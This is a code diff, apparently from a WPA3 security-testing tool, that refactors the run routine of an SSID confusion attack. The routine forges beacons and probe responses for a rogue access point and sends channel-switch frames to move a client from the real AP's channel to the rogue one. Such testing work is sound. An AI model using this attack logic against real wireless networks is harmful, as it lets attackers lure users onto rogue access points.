@@ -7,7 +7,6 @@
 #include "interrupt.h"
 #include "system/hw_capabilities.h"
 namespace wpa3_tester::ssid_confusion {
-using namespace Tins;
 using namespace std;
 using namespace chrono;
 void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
@@ -18,16 +17,12 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
 	setup_real_AP_RSN_frames(att_cfg.at("beacon_timeout_sec"));
     auto confused_beacon = make_confused_beacon(*beacon,
         rogue_ap.get(SK::mac), netconfig.rogue_channel, confused_ssid);
-    probe_resp = std::make_unique<Dot11ProbeResponse>(beacon_to_probe_resp(*confused_beacon, netconfig.rogue_channel));
-	{
-		RadioTap _rt;
-		_rt.inner_pdu(*beacon);
-		const frame_raw_t csa_raw = _rt.serialize();
-		csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, &csa_raw, sta.get(SK::mac), true);
-	}
+    const frame_raw_t confused_beacon_raw = confused_beacon->serialize();
+    probe_resp = beacon_to_probe_resp(confused_beacon_raw, netconfig.rogue_channel);
+	csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, &beacon_raw_, sta.get(SK::mac), true);
 	csa_ap_tsf0 = beacon->timestamp();
 	csa_capture_time = steady_clock::now();
-    Dot11Beacon legacy_beacon = expected_vht_beacon_attack::build_legacy_beacon(*beacon);
+	const frame_raw_t legacy_raw = expected_vht_beacon_attack::build_legacy_beacon(beacon_raw_);
     // BPF: AP + client traffic only
 	const string bpf = "not (type ctl subtype ack) and"
 					"(ether host " + ap.get(SK::permanent_mac) + " or ether host " +
@@ -36,10 +31,10 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
 	const bool prefer_active = att_cfg.at("prefer_active");
 	// rogue channel ACKs: active monitor avoids AP VIF responding to client's SAE auth frames
 	setup_ack_iface(rs, rogue_ap, rogue_ap.get(SK::mac),
-		netconfig.rogue_channel, prefer_active, rogue_ap->get_ap_iface(), *confused_beacon);
+		netconfig.rogue_channel, prefer_active, rogue_ap->get_ap_iface(), confused_beacon_raw);
 	//real channel ACKs: rogue_sta uses its own MAC (no spoofing), AP registers real AP as station
 	setup_ack_iface(rs, rogue_sta, rogue_sta.get(SK::mac),
-		netconfig.real_channel, prefer_active, rogue_sta->get_ap_iface(), *beacon);
+		netconfig.real_channel, prefer_active, rogue_sta->get_ap_iface(), beacon_raw_);
 	sock_real = make_unique<MonitorSocket>(rogue_sta.get(SK::iface), rogue_sta[SK::netns]);
 	sock_rogue = make_unique<MonitorSocket>(rogue_ap.get(SK::iface), rogue_ap[SK::netns]);
 	sock_real->set_filter(bpf);
@@ -83,7 +78,7 @@ void SsidConfusion::run(RunStatus &rs, int timeout_sec) {
             		send_to_real(csa_frame);
             		//interruptible_sleep(milliseconds(100)); //TODo
             	}
-            	send_to_real(legacy_beacon); //TODO hould be here?
+            	send_to_real(legacy_raw); //TODO should be here?
             }
             next_beacon += milliseconds(beacon_ms);
         }
